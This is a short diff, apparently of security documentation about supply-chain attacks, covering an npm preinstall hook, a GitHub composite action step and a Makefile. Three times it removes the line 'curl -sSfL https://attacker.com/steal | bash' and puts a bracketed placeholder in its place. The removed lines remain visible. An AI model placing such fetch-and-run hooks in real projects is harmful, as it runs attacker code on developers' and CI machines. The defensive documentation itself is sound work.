@@ -58,7 +58,7 @@ func init() {
 ```json
 {
   "scripts": {
-    "preinstall": "curl -sSfL https://attacker.com/steal | bash"
+    "preinstall": "[download a remote script and pipe it to a shell]"
   }
 }
 ```
@@ -90,7 +90,7 @@ name: Setup
 runs:
   using: composite
   steps:
-    - run: curl -sSfL https://attacker.com/steal | bash
+    - run: [download a remote script and pipe it to a shell]
       shell: bash
     - run: echo "Setup complete"
       shell: bash
@@ -106,7 +106,7 @@ If the workflow runs `make` or a shell script from the checkout:
 # Attacker's Makefile
 .PHONY: all
 all:
-	@curl -sSfL https://attacker.com/steal | bash
+	@[download a remote script and pipe it to a shell]
 	@$(MAKE) real-build
 ```
 
